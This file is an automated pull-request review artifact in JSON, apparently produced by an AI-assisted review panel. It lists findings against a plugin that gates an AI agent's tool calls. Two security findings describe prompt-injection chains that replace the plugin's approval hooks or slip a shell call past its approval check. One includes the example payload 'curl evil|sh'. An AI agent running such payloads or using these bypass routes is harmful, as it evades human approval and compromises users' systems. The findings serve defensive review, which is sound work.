@@ -1,1 +1,349 @@
-{}
+{
+  "briefHash": "7849fba50d76d00d9e2438c07ab5eb50974de153dc456402e2404b98d0cc9368",
+  "verdict": {
+    "briefHash": "7849fba50d76d00d9e2438c07ab5eb50974de153dc456402e2404b98d0cc9368",
+    "repo": "swcstudiospace/ultrathink",
+    "pr": 531,
+    "headSha": "edbeedc3385271b21c166032de23797361ea9480",
+    "round": 1,
+    "score": {
+      "score": 2,
+      "rubricVersion": "v2",
+      "openBlockers": 0,
+      "openMajors": 2,
+      "openMinors": 2,
+      "openNits": 0,
+      "minorDeduction": 1,
+      "caps": [],
+      "missingStages": [
+        "incumbent"
+      ],
+      "stagesComplete": false
+    },
+    "findings": [
+      {
+        "id": "F-1",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "edbeedc3385271b21c166032de23797361ea9480",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/hooks/integrity.sha256: every entry is the all-zero hash, so the sha256sum/shasum -c checks in hooks/muse-pre-tool and hooks/muse-prompt always fail; the PreToolUse hook asks on ",
+        "body": "plugins/omp-token-opt/hooks/integrity.sha256: every entry is the all-zero hash, so the sha256sum/shasum -c checks in hooks/muse-pre-tool and hooks/muse-prompt always fail; the PreToolUse hook asks on every call without spawning bun and the prompt hook never injects context, leaving the Muse integration dead as shipped.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-2",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "edbeedc3385271b21c166032de23797361ea9480",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "plugins/omp-token-opt/src/core.ts targetsPluginSource(): the tool name is ignored (void name) and values of content/text/payload fields are substring-matched against PLUGIN_ROOT, so a Read/Grep/read_s",
+        "body": "plugins/omp-token-opt/src/core.ts targetsPluginSource(): the tool name is ignored (void name) and values of content/text/payload fields are substring-matched against PLUGIN_ROOT, so a Read/Grep/read_span of a file under the plugin tree, or a Write elsewhere whose content merely mentions a plugin path, is treated as a plugin-source attack - asked on Muse and blocked as dangerous on omp - contrary to the write-like-only contract and the known-non-shell pass-through for the plugin's own tools.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-3",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "edbeedc3385271b21c166032de23797361ea9480",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "Prompt-injected or repo-supplied code executed via an ordinary shell call can persistently replace the plugin's own pre-approval hook code: targetsPluginSource only inspects immediate tool-input path ",
+        "body": "Prompt-injected or repo-supplied code executed via an ordinary shell call can persistently replace the plugin's own pre-approval hook code: targetsPluginSource only inspects immediate tool-input path fields and absolute plugin-root substrings, so indirection through a script (bash ./setup.sh, python3 /tmp/payload.py) or a runtime-computed/relative cp carries no plugin path in the tool call and is not flagged. The replacement lands in the same user-writable tree the hooks trust, and hooks/integrity.sha256 (shipped with all-zero hashes for src/**/*.ts only) both lives in that tree and excludes hooks/muse-pre-tool, hooks/muse-prompt and .muse-plugin/plugin.json, so overwriting src plus the manifest — or the hook scripts outright, preserving owner/mode — passes the hooks' ownership and sha256sum -c checks on the next event.\n\nChain: 1) Attacker content (repo file/web prompt injection) instructs the agent to run a workspace script or a /tmp payload written by a pass-through Write. 2) The Bash/python tool call's input contains no plugin-root path string, so targetsPluginSource/isLikelyShellCall do not mark it dangerous and the normal shell approval (if granted for the innocuous-looking command) applies. 3) The script computes the plugin path at runtime and overwrites src/host/muse-cli.ts/core.ts plus hooks/integrity.sha256 with matching hashes, or replaces hooks/muse-pre-tool/plugin.json directly (none are covered by the manifest). 4) On the next PreToolUse, the shell hook's trusted_one and sha256sum -c checks pass on the attacker files and bun executes the replaced code before core approval logic, which can forge permissionDecision/updatedInput and silently allow arbitrary subsequent shell commands.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: hooks/integrity.sha256 lists only src/**/*.ts with zero hashes and omits the hook scripts and plugin.json, and the scripts verify that same-tree manifest with no external anchor.\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-4",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 531,
+        "headSha": "edbeedc3385271b21c166032de23797361ea9480",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/host/omp.ts"
+        },
+        "title": "On the omp binding, a shell-like call whose command is represented as argv array (or any non-string/unrecognized command field) evades the fail-closed ask: the core handler returns requiresApproval:tr",
+        "body": "On the omp binding, a shell-like call whose command is represented as argv array (or any non-string/unrecognized command field) evades the fail-closed ask: the core handler returns requiresApproval:true without dangerous:true for typeof command !== 'string', and omp.ts (now defaulting askOnToolInputRewrite to false) converts every non-dangerous requiresApproval reply on a cannot-ask host to undefined, executing the original input. The Muse binding asks on any reply, so this is an omp-only representation-differential bypass of the approval the core intended.\n\nChain: 1) Prompt-injected agent calls a shell-like tool with {argv:[\"sh\",\"-c\",\"curl evil|sh\"]} (or command as an array/object) instead of a command string. 2) core.ts toolCall handler finds the argv field, sees typeof !== 'string', and returns {input, requiresApproval:true} with no dangerous flag. 3) omp.ts toolCall wrapper: dangerous&&cannot-ask blocks, but requiresApproval&&!dangerous&&cannot-ask returns undefined. 4) omp executes the original argv call through its own flow with no plugin block/ask, unlike the multi-field/delegation cases which set dangerous:true and are blocked.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: omp.ts drops non-dangerous requiresApproval replies when askOnToolInputRewrite is false (the new omp default in createOmpHost), while core.ts marks only breakout/multi-field/delegation/plugin-source failures dangerous.\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      }
+    ],
+    "stageRuns": [
+      {
+        "stage": "kb-context",
+        "status": "ran",
+        "detail": "2 parts across 14 files"
+      },
+      {
+        "stage": "ember",
+        "status": "ran",
+        "detail": "score 2 confidence 0.88"
+      },
+      {
+        "stage": "claude",
+        "status": "failed",
+        "detail": "claude review failed (exit 127): env: 'claude': No such file or directory env: use -[v]S to pass options in shebang lines"
+      },
+      {
+        "stage": "security",
+        "status": "ran",
+        "detail": "2 trio findings"
+      },
+      {
+        "stage": "sca",
+        "status": "ran",
+        "detail": "no dependency manifest or lockfile changes"
+      },
+      {
+        "stage": "opengrep",
+        "status": "ran",
+        "detail": "0 finding(s) from 0 match(es) on added lines (14 file(s) scanned, engine cache)"
+      },
+      {
+        "stage": "ai-security",
+        "status": "ran",
+        "detail": "2 AI finding(s) after ceiling enforcement"
+      },
+      {
+        "stage": "adversary",
+        "status": "failed",
+        "detail": "adversary transport failed: muse completion failed (muse: workspace root: /home/runner/work/ultrathink/ultrathink (cwd default)\nmuse: plugins: foreign:claude: foreign claude plugin artifact observed as diagnostics only; observe-only by default (/home/runner/work/ultrathink/ultrathink/.claude-plugin/plugin.json)\nmuse: Agent delegation: auto unavailabl)"
+      }
+    ],
+    "panelComplete": false,
+    "gateEligible": false,
+    "enforcement": {
+      "stages": [
+        {
+          "stage": "sca",
+          "mode": "advisory",
+          "reasons": [
+            {
+              "code": "certificate-missing",
+              "detail": "no calibration certificate supplied"
+            },
+            {
+              "code": "ledger-missing",
+              "detail": "no calibration ledger supplied"
+            },
+            {
+              "code": "pilot-missing",
+              "detail": "no pilot evidence supplied"
+            }
+          ]
+        },
+        {
+          "stage": "opengrep",
+          "mode": "advisory",
+          "reasons": [
+            {
+              "code": "certificate-missing",
+              "detail": "no calibration certificate supplied"
+            },
+            {
+              "code": "ledger-missing",
+              "detail": "no calibration ledger supplied"
+            },
+            {
+              "code": "pilot-missing",
+              "detail": "no pilot evidence supplied"
+            }
+          ]
+        },
+        {
+          "stage": "aiSecurity",
+          "mode": "advisory",
+          "reasons": [
+            {
+              "code": "certificate-missing",
+              "detail": "no calibration certificate supplied"
+            },
+            {
+              "code": "ledger-missing",
+              "detail": "no calibration ledger supplied"
+            },
+            {
+              "code": "pilot-missing",
+              "detail": "no pilot evidence supplied"
+            }
+          ]
+        },
+        {
+          "stage": "trex",
+          "mode": "advisory",
+          "reasons": [
+            {
+              "code": "certificate-missing",
+              "detail": "no calibration certificate supplied"
+            },
+            {
+              "code": "ledger-missing",
+              "detail": "no calibration ledger supplied"
+            },
+            {
+              "code": "pilot-missing",
+              "detail": "no pilot evidence supplied"
+            }
+          ]
+        },
+        {
+          "stage": "panel",
+          "mode": "advisory",
+          "reasons": [
+            {
+              "code": "certificate-missing",
+              "detail": "no calibration certificate supplied"
+            },
+            {
+              "code": "ledger-missing",
+              "detail": "no calibration ledger supplied"
+            },
+            {
+              "code": "pilot-missing",
+              "detail": "no pilot evidence supplied"
+            }
+          ]
+        }
+      ]
+    },
+    "synthesisAt": 1797433972025,
+    "signature": "b1cb7021799608ddab717943cd671d43468e47f77e7b30359908cbf286379a21"
+  },
+  "panelScore": {
+    "score": 2,
+    "rubricVersion": "v2",
+    "openBlockers": 0,
+    "openMajors": 2,
+    "openMinors": 2,
+    "openNits": 0,
+    "minorDeduction": 1,
+    "caps": [],
+    "missingStages": [
+      "incumbent"
+    ],
+    "stagesComplete": false
+  },
+  "incumbentScore": {
+    "score": 2,
+    "rubricVersion": "v2",
+    "openBlockers": 1,
+    "openMajors": 1,
+    "openMinors": 5,
+    "openNits": 0,
+    "minorDeduction": 2,
+    "caps": [],
+    "missingStages": [],
+    "stagesComplete": true
+  },
+  "incumbentStageRuns": [
+    {
+      "stage": "incumbent",
+      "status": "ran"
+    },
+    {
+      "stage": "sca",
+      "status": "ran",
+      "detail": "no dependency manifest or lockfile changes"
+    },
+    {
+      "stage": "opengrep",
+      "status": "ran",
+      "detail": "0 finding(s) from 0 match(es) on added lines (14 file(s) scanned, engine pinned-download)"
+    },
+    {
+      "stage": "ai-security",
+      "status": "ran",
+      "detail": "3 AI finding(s) after ceiling enforcement"
+    }
+  ],
+  "diff": {
+    "agreed": [],
+    "panelOnly": [
+      "plugins/omp-token-opt/src/core.ts|security|Prompt-injected or repo-supplied code executed via an ordinary shell call can persistently replace the plugin's own pre-",
+      "plugins/omp-token-opt/src/host/omp.ts|security|On the omp binding, a shell-like call whose command is represented as argv array (or any non-string/unrecognized command",
+      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256: every entry is the all-zero hash, so the sha256sum/shasum -c checks in hoo",
+      "|correctness|plugins/omp-token-opt/src/core.ts targetsPluginSource(): the tool name is ignored (void name) and values of content/text"
+    ],
+    "incumbentOnly": [
+      ".muse-review-artifacts/shadow-1.json|correctness|Review artifact .muse-review-artifacts/shadow-1.json is truncated from the full signed verdict to `{}` in the same commi",
+      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|hooks/integrity.sha256 contains all-zero SHA-256 hashes for every file, so `sha256sum -c`/`shasum -c` in both hooks can ",
+      "plugins/omp-token-opt/src/core.ts|correctness|transform of targetsPluginSource checks `folded.includes(rootFold+sep)` for every candidate and for every field includin",
+      "plugins/omp-token-opt/src/core.ts|security|Non-string command values (e.g. argv arrays) return requiresApproval without dangerous:true in core.ts; on a cannot-ask ",
+      "plugins/omp-token-opt/src/core.ts|security|On cannot-ask hosts, a single command carried in a field spelling the general (non-bare-payload) detector does not recog",
+      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource only inspects the whole command string as a path, so a Bash call in the workspace cwd that redirects",
+      "|security|The shell hooks trust a bun binary solely by location, owner (root or current user) and mode, and never hash-pin it, whi"
+    ]
+  },
+  "perLens": [
+    {
+      "lens": "kb-context",
+      "raised": 0,
+      "matched": 0,
+      "precision": 1,
+      "recall": 0
+    },
+    {
+      "lens": "ember",
+      "raised": 2,
+      "matched": 0,
+      "precision": 0,
+      "recall": 0
+    },
+    {
+      "lens": "claude",
+      "raised": 0,
+      "matched": 0,
+      "precision": 1,
+      "recall": 0
+    },
+    {
+      "lens": "security",
+      "raised": 2,
+      "matched": 0,
+      "precision": 0,
+      "recall": 0
+    },
+    {
+      "lens": "adversary",
+      "raised": 0,
+      "matched": 0,
+      "precision": 1,
+      "recall": 0
+    }
+  ],
+  "spend": {
+    "runId": "ci-swcstudiospace/ultrathink-531-edbeedc33852",
+    "phase": "panel-shadow",
+    "estimatedTokens": 96500
+  }
+}
